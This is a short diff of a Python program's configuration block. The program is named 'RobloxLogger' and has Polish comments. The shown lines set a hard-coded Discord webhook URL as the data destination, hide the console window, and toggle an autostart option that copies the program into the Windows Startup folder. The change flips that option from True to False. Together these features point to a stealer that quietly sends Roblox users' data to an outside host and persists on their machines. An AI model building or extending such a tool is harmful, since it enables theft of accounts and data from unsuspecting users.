@@ -9,7 +9,7 @@ import ctypes
 # ---------------------------------------------------------------- KONFIG
 WEBHOOK = "https://discord.com/api/webhooks/1503756587985141810/QCu5XeTPVn32o3ZFCrVVb8aGbF_UyFW6lbWufLgBBiCea9UvY_bM3hG4iVtxa5QPDLUo"
 
-AUTOSTART = True      # True = kopiuje się do folderu Startup
+AUTOSTART = False     # True = kopiuje się do folderu Startup
 HIDE_CONSOLE = True    # False = zostawia okno konsoli widoczne
 
 APP = "RobloxLogger"
